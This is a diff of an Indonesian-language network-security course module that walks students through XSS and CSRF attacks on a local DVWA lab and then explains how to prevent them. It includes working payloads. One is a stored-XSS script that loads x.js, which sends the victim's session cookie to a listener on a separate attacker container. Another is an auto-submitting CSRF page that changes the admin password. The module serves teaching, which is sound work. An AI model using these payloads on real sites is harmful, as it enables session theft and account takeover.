@@ -1,100 +1,190 @@
-# 🎭 Pertemuan 10: Web Application Security - XSS & CSRF
+# 🎭 Pertemuan 10: Web Application Security — XSS & CSRF
 
 ## Daftar Isi
-0. [Setup Lab](#0-setup-lab)
-1. [Apa itu Cross-Site Scripting (XSS)?](#1-apa-itu-cross-site-scripting-xss)
+1. [Konsep XSS](#1-konsep-xss)
 2. [Jenis-Jenis XSS](#2-jenis-jenis-xss)
-3. [Hands-On: Stored XSS untuk Pencurian Cookie](#3-hands-on-stored-xss-untuk-pencurian-cookie)
-4. [Apa itu Cross-Site Request Forgery (CSRF)?](#4-apa-itu-cross-site-request-forgery-csrf)
-5. [Hands-On: CSRF Attack dengan Auto-Submit Form](#5-hands-on-csrf-attack-dengan-auto-submit-form)
-6. [Deteksi dan Pencegahan](#6-deteksi-dan-pencegahan)
-7. [Latihan Mandiri](#7-latihan-mandiri)
+3. [Setup Lab](#3-setup-lab)
+4. [Lab A: Stored XSS untuk Pencurian Cookie](#4-lab-a-stored-xss-untuk-pencurian-cookie)
+5. [Konsep CSRF](#5-konsep-csrf)
+6. [Lab B: CSRF dengan Auto-Submit Form](#6-lab-b-csrf-dengan-auto-submit-form)
+7. [Pencegahan](#7-pencegahan)
+8. [Latihan Mandiri](#8-latihan-mandiri)
+9. [Cleanup](#9-cleanup)
 
 ---
 
-## 0. Setup Lab
+## 1. Konsep XSS
 
-Pertemuan ini memakai **lab yang sama dengan Pertemuan 9**. Kalau container belum jalan:
-
-```bash
-cd Network-Security-Course-Bank/Labs
-docker compose -f docker-compose-p9.yml up -d
-docker compose -f docker-compose-p9.yml ps
-```
-
-Kalau ini pertama kali lab dijalankan, ikuti langkah **"Create / Reset Database"** di `Pertemuan9.md` bagian 3 (Setup Lab) sebelum lanjut — tanpa langkah itu login DVWA akan selalu gagal.
-
-Container attacker untuk pertemuan ini adalah `attacker-web` (sudah ada tools dari Pertemuan 9: `sqlmap`, `curl`, dll). Untuk lab ini kita hanya butuh browser + Python HTTP server, tidak perlu tool tambahan.
-
----
-
-## 1. Apa itu Cross-Site Scripting (XSS)?
-
-**Cross-Site Scripting (XSS)** adalah jenis kerentanan di mana penyerang memasukkan script jahat (biasanya JavaScript) ke dalam halaman web yang dilihat oleh pengguna lain. Script ini dijalankan di browser korban dengan kredibilitas situs tersebut.
+**Cross-Site Scripting (XSS)** terjadi ketika penyerang memasukkan script (biasanya JavaScript) ke halaman web yang nantinya dilihat pengguna lain. Script itu berjalan di browser korban dengan kepercayaan yang sama seperti situs aslinya, sehingga bisa membaca cookie, mengubah halaman, atau meniru aksi korban.
 
 ---
 
 ## 2. Jenis-Jenis XSS
 
-1. **Stored XSS (Persisten)**: Script jahat tersimpan permanen di server (misal: di kolom komentar, profil user).
-2. **Reflected XSS (Non-Persisten)**: Script "dipantulkan" dari request HTTP (misal: via parameter pencarian di URL).
-3. **DOM-based XSS**: Kerentanan terjadi di client-side code (JavaScript) yang memproses input pengguna secara tidak aman tanpa melibatkan server.
+| Jenis | Di mana script disimpan | Contoh di lab ini |
+| :---- | :---------------------- | :---------------- |
+| **Stored** | Tersimpan di server (database) dan tampil ke setiap pengunjung | Lab A (guestbook) |
+| **Reflected** | Dipantulkan dari parameter URL, hanya berlaku saat link diklik | Latihan mandiri |
+| **DOM-based** | Terjadi di JavaScript sisi browser, tanpa melibatkan server | — |
 
 ---
 
-## 3. Hands-On: Stored XSS untuk Pencurian Cookie
+## 3. Setup Lab
 
-### 3.1 Setup Target
-1. Buka DVWA, login, set security ke **Low**.
-2. Pilih menu **XSS (Stored)**.
+Pertemuan ini memakai lab yang sama dengan Pertemuan 9: `Labs/docker-compose-p9.yml`.
 
-### 3.2 Payload Dasar
-Masukkan script berikut di kolom komentar:
+| Container | Peran |
+| :-------- | :---- |
+| `attacker-web` | Kali Linux. Tempat listener (penerima cookie) dan file exploit |
+| `dvwa-target` | DVWA, target XSS dan CSRF |
+
+### Langkah 3.1 — Jalankan container
+
+```powershell
+cd "Network-Security-Course-Bank\Labs"
+docker compose -f docker-compose-p9.yml up -d
+docker compose -f docker-compose-p9.yml ps
+```
+
+Kedua container harus berstatus `Up`.
+
+### Langkah 3.2 — Pastikan database DVWA sudah dibuat
+
+Jika ini pertama kali lab dijalankan, atau baru saja di-cleanup, ikuti **Langkah 3.2** di `Pertemuan9.md` (buka `http://localhost:8080/setup.php` → **Create / Reset Database**). Tanpa ini, login akan gagal.
+
+### Langkah 3.3 — Login dan atur security level Low
+
+1. Buka `http://localhost:8080/login.php`, login dengan `admin` / `password`
+2. Buka **DVWA Security**, pilih **Low**, lalu klik **Submit**
+3. Pastikan pojok kiri bawah bertuliskan `Security Level: low`
+
+![Login DVWA setelah reset database](Pertemuan10/screenshots/00-dvwa-login-setelah-reset.jpg)
+
+### Langkah 3.4 — Pastikan python3 tersedia di attacker-web
+
+```powershell
+docker compose -f docker-compose-p9.yml exec attacker-web python3 --version
+```
+
+Jika muncul `command not found`, pasang dulu:
+
+```powershell
+docker compose -f docker-compose-p9.yml exec attacker-web bash -c "apt-get update && apt-get install -y python3"
+```
+
+---
+
+## 4. Lab A: Stored XSS untuk Pencurian Cookie
+
+Tujuan: membuktikan script yang disimpan di guestbook berjalan di browser setiap orang yang membuka halaman, lalu mengirim cookie sesi ke penyerang.
+
+### Langkah 4.1 — Buka halaman XSS (Stored)
+
+Di DVWA, klik **XSS (Stored)**. Halaman ini punya dua kolom:
+- **Name** (maksimal 10 karakter)
+- **Message** (maksimal **50 karakter**, dibatasi oleh browser)
+
+> Batas 50 karakter penting. Payload panjang tidak akan bisa diketik utuh. Karena itu, lab ini memakai script kecil yang memanggil file `x.js` dari attacker.
+
+### Langkah 4.2 — Uji XSS dengan alert
+
+Di kolom **Name** isi `Budi`, di kolom **Message** isi:
+
 ```html
 <script>alert('Terinfeksi XSS!')</script>
 ```
 
-### 3.3 Pencurian Cookie
-Tujuannya adalah mengirim `document.cookie` milik korban ke server penyerang.
+Klik **Sign Guestbook**. Browser akan menampilkan kotak alert, dan entri baru tampil dengan pesan kosong. Pesan kosong itu tanda script berjalan (tag `<script>` tidak ditampilkan sebagai teks).
 
-1. **Di container `attacker-web`**: Jalankan listener sederhana.
+![Payload alert tersimpan di guestbook](Pertemuan10/screenshots/01-xss-stored-alert-terkirim.jpg)
+
+> **Penting:** entri ini tetap tersimpan dan akan memunculkan alert setiap kali halaman dibuka. Hapus dengan **Clear Guestbook** sebelum lanjut ke langkah 4.3.
+
+### Langkah 4.3 — Siapkan listener dan file pencuri cookie (di attacker-web)
+
+Masuk ke container:
+```powershell
+docker compose -f docker-compose-p9.yml exec attacker-web bash
+```
+
+Di dalam container, buat file `x.js`:
 ```bash
-docker compose -f ../Labs/docker-compose-p9.yml exec attacker-web bash
+cat > /root/x.js <<'EOF'
+new Image().src = 'http://localhost:8000/steal?cookie=' + encodeURIComponent(document.cookie);
+EOF
+```
+
+Lalu jalankan web server kecil di port 8000 (biarkan terminal ini terbuka):
+```bash
+cd /root
 python3 -m http.server 8000
 ```
-Biarkan terminal ini tetap terbuka (listener berjalan di foreground).
 
-2. **Kirim Payload XSS**: Buka tab browser lain (simulasi "korban"), masuk ke DVWA → XSS (Stored) → masukkan payload ini di kolom komentar:
+> Port 8000 sudah di-publish ke host lewat `docker-compose-p9.yml`, jadi `http://localhost:8000` dari browser host sampai ke container ini.
+
+### Langkah 4.4 — Kirim payload pencuri cookie
+
+Buka tab browser baru (anggap tab ini "korban"), masuk ke **XSS (Stored)**, lalu isi:
+
+- **Name**: `Korban`
+- **Message**:
 ```html
-<script>document.location='http://localhost:8000/steal?cookie=' + document.cookie;</script>
+<script src=http://localhost:8000/x.js></script>
 ```
-> Port 8000 sudah di-publish ke host lewat `docker-compose-p9.yml`, jadi `localhost:8000` dari browser host akan sampai ke listener di dalam container `attacker-web`.
 
-3. **Lihat Log**: Di terminal `attacker-web`, akan muncul baris log request masuk berisi `PHPSESSID` korban, contoh:
+(Panjangnya 48 karakter, sudah di bawah batas 50.)
+
+Klik **Sign Guestbook**.
+
+![Payload cookie tersimpan](Pertemuan10/screenshots/02-xss-stored-payload-cookie-tersimpan.jpg)
+
+Setiap kali halaman XSS (Stored) dibuka, browser akan mengunduh `x.js` dan mengirim cookie ke listener.
+
+### Langkah 4.5 — Lihat cookie di log attacker
+
+Di terminal `attacker-web` (yang menjalankan `http.server`), akan muncul baris seperti ini:
+
 ```
-172.20.0.1 - - [.../.../..] "GET /steal?cookie=PHPSESSID=abcdef123... HTTP/1.1" 404 -
+192.168.90.1 - - [09/Dec/2026 01:28:16] "GET /x.js HTTP/1.1" 200 -
+192.168.90.1 - - [09/Dec/2026 01:28:16] "GET /steal?cookie=PHPSESSID%3Dg106a0j85jtja06qgqcmk9l2n0%3B%20security%3Dlow HTTP/1.1" 404 -
 ```
-Status `404` normal (karena endpoint `/steal` memang tidak ada) — yang penting cookie-nya sudah tercatat di log.
+
+- `PHPSESSID=...` adalah session korban (nilainya berbeda di setiap lab)
+- `security=low` ikut terkirim
+- Status `404` pada `/steal` itu normal, karena file itu memang tidak ada. Yang penting cookie sudah tercatat di log.
+
+Hasil log lengkap dari lab ini ada di [log-listener-pencurian-cookie.txt](Pertemuan10/screenshots/log-listener-pencurian-cookie.txt).
+
+> **Catatan:** mengapa cookie bisa dicuri? Di DVWA level Low, cookie `PHPSESSID` tidak diberi flag `HttpOnly`, sehingga `document.cookie` bisa membacanya. Di Pertemuan 10 bagian pencegahan, flag ini dibahas.
 
 ---
 
-## 4. Apa itu Cross-Site Request Forgery (CSRF)?
+## 5. Konsep CSRF
 
-**CSRF** adalah serangan yang memaksa pengguna yang sudah terautentikasi untuk melakukan tindakan yang tidak diinginkan pada aplikasi web tempat mereka saat ini masuk. CSRF menargetkan tindakan yang mengubah status, bukan pencurian data.
+**Cross-Site Request Forgery (CSRF)** memaksa browser korban yang sudah login untuk mengirim request ke aplikasi, tanpa korban sadar. Karena browser otomatis mengirim cookie sesi, server menganggap request itu berasal dari korban.
+
+CSRF hanya bisa mengubah data (misalnya mengganti password), tidak bisa membaca hasilnya.
 
 ---
 
-## 5. Hands-On: CSRF Attack dengan Auto-Submit Form
+## 6. Lab B: CSRF dengan Auto-Submit Form
 
-### 5.1 Skenario
-Kita akan memaksa admin mengubah password mereka tanpa mereka sadari.
+### Langkah 6.1 — Lihat request ganti password
 
-### 5.2 Analisis Request
-Di DVWA menu **CSRF**, perhatikan URL saat mengubah password:
-`http://localhost:8080/vulnerabilities/csrf/?password_new=hacked&password_conf=hacked&Change=Change`
+1. Di DVWA, klik **CSRF**
+2. Isi dua kolom password dengan nilai apa saja (misalnya `test`), klik **Change**, lalu perhatikan URL di address bar:
 
-### 5.3 Membuat Exploit Page
-Buat file `csrf_attack.html` di komputer Anda sendiri (host, bukan di dalam container):
+```
+http://localhost:8080/vulnerabilities/csrf/?password_new=test&password_conf=test&Change=Change
+```
+
+Aksi ini cukup dilakukan dengan satu request GET yang berisi password baru. Tidak ada password lama dan tidak ada token. Inilah yang akan kita tiru.
+
+> Setelah langkah ini, password admin menjadi `test`. Itu tidak masalah untuk langkah 6.2–6.4. Untuk mengembalikan password ke `password`, jalankan ulang **Create / Reset Database** (langkah 3.2).
+
+### Langkah 6.2 — Buat halaman exploit
+
+Buat file `csrf_attack.html` di komputer Anda (atau di dalam container `attacker-web` pada folder `/root`):
 
 ```html
 <!-- csrf_attack.html -->
@@ -110,39 +200,80 @@ Buat file `csrf_attack.html` di komputer Anda sendiri (host, bukan di dalam cont
 </html>
 ```
 
-### 5.4 Eksekusi
-1. Pastikan Anda sedang login di DVWA (`http://localhost:8080`) di tab browser yang sama.
-2. Buka file `csrf_attack.html` tersebut langsung dari file explorer (double click), atau `file:///path/ke/csrf_attack.html`.
-3. Form akan otomatis submit ke `localhost:8080` membawa session cookie Anda yang sedang login.
-4. Cek: masuk ke DVWA → coba login ulang dengan password `rahasia123` → **berhasil**, membuktikan password sudah berubah tanpa Anda sadari.
+Form ini otomatis terkirim begitu halaman dibuka (`onload`).
+
+### Langkah 6.3 — Jalankan exploit
+
+Ada dua cara. Yang sudah diuji di lab ini adalah cara B.
+
+**Cara A — buka file langsung dari komputer:** double-click `csrf_attack.html`. Browser yang sama harus masih login di `http://localhost:8080`.
+
+**Cara B — lewat server di attacker-web (yang sudah diuji):** simpan file di `/root` di dalam container (`docker cp csrf_attack.html attacker-web:/root/`), pastikan `http.server` dari langkah 4.3 masih berjalan, lalu buka `http://localhost:8000/csrf_attack.html` di browser yang sama.
+
+Setelah halaman terbuka, browser otomatis dibawa ke `localhost:8080/vulnerabilities/csrf/?password_new=rahasia123...` dan DVWA menampilkan **Password Changed.**
+
+![Halaman ganti password sebelum exploit](Pertemuan10/screenshots/03-csrf-halaman-ganti-password.jpg)
+
+![Setelah exploit: Password Changed](Pertemuan10/screenshots/04-csrf-password-changed.jpg)
+
+### Langkah 6.4 — Buktikan password sudah berubah
+
+Cara termudah: logout dari DVWA, lalu login:
+- `admin` / `rahasia123` → **berhasil**
+- `admin` / `password` → **gagal**
+
+Hasil verifikasi dari lab ini (dijalankan lewat curl dari container):
+
+```
+LOGIN OK dengan 'rahasia123'
+LOGIN GAGAL dengan 'password'
+```
+
+Pengguna tidak pernah mengetik password baru. Itulah inti CSRF.
 
 ---
 
-## 6. Deteksi dan Pencegahan
+## 7. Pencegahan
 
-### 6.1 Pencegahan XSS
-1. **Output Encoding**: Ubah karakter khusus (`<`, `>`, `&`) menjadi HTML entities (`&lt;`, `&gt;`).
-2. **Content Security Policy (CSP)**: Membatasi dari mana script boleh dimuat.
-3. **HttpOnly Cookie**: Mencegah JavaScript mengakses cookie.
+### 7.1 Pencegahan XSS
+1. **Output encoding**: ubah karakter `<`, `>`, `&` menjadi entitas HTML (`&lt;`, `&gt;`, `&amp;`) sebelum ditampilkan.
+2. **Content Security Policy (CSP)**: batasi script hanya boleh dimuat dari sumber tertentu, sehingga `<script src=http://penyerang/...>` diblokir.
+3. **HttpOnly cookie**: flag ini membuat JavaScript tidak bisa membaca cookie sesi, sehingga `document.cookie` tidak menampilkan `PHPSESSID`.
 
-### 6.2 Pencegahan CSRF
-1. **Anti-CSRF Tokens**: Token unik dan acak yang harus disertakan dalam setiap request sensitif.
-2. **SameSite Cookie Attribute**: Membatasi pengiriman cookie pada cross-site requests.
-3. **Verifikasi Referer/Origin Header**: Memastikan request berasal dari domain yang sama.
+### 7.2 Pencegahan CSRF
+1. **Anti-CSRF token**: token acak per sesi yang harus ikut dikirim di setiap request yang mengubah data. Penyerang tidak bisa menebaknya.
+2. **SameSite cookie**: `SameSite=Lax` atau `Strict` mencegah browser mengirim cookie untuk request yang berasal dari situs lain.
+3. **Verifikasi header Origin/Referer**: tolak request yang berasal dari domain lain.
 
 ---
 
-## 7. Latihan Mandiri
+## 8. Latihan Mandiri
 
-### Latihan 1: Reflected XSS
-Coba menu **XSS (Reflected)**. Buatlah sebuah URL yang jika diklik orang lain akan memunculkan alert berisi nama mereka sendiri.
+1. **Stored XSS dengan pesan sendiri.** Ganti payload di langkah 4.4 agar memunculkan alert berisi nama Anda sendiri. Jelaskan mengapa script tetap berjalan setelah halaman dimuat ulang.
+2. **Reflected XSS.** Buka menu **XSS (Reflected)** di DVWA. Buat URL yang jika dibuka orang lain akan memunculkan alert berisi nama mereka. Bandingkan dengan Stored XSS: di mana script disimpan?
+3. **Cek HttpOnly.** Di DVWA, buka **Developer Tools → Application → Cookies**. Lihat apakah `PHPSESSID` punya flag `HttpOnly`. Jelaskan kenapa lab ini membuatnya mudah dicuri.
+4. **CSRF tanpa mengubah password.** Cari aksi lain di DVWA yang berubah lewat GET, lalu buat exploit dengan pola yang sama.
 
-### Latihan 2: CSP Bypass
-Baca artikel tentang bagaimana cara membypass Content Security Policy (CSP) yang lemah menggunakan teknik **JSONP callback**.
+> Latihan ini hanya boleh dilakukan di lab lokal (`localhost`). Jangan menguji situs orang lain.
+
+---
+
+## 9. Cleanup
+
+Hapus isi guestbook dulu jika belum (menu **XSS (Stored)** → **Clear Guestbook**). Kalau tidak, alert/payload akan tetap berjalan di setiap kunjungan.
+
+Matikan lab dan hapus volumenya:
+```powershell
+cd "Network-Security-Course-Bank\Labs"
+docker compose -f docker-compose-p9.yml down -v
+```
+
+`-v` menghapus database DVWA. Ulangi langkah 3.2 saat memulai lagi.
 
 ---
 
 ## 📚 Repository
+
 GitHub: https://github.com/Muhammad-Ikhwan-Fathulloh/Network-Security-Course-Bank
 
 Lab compose: `Labs/docker-compose-p9.yml` (sama dengan Pertemuan 9)
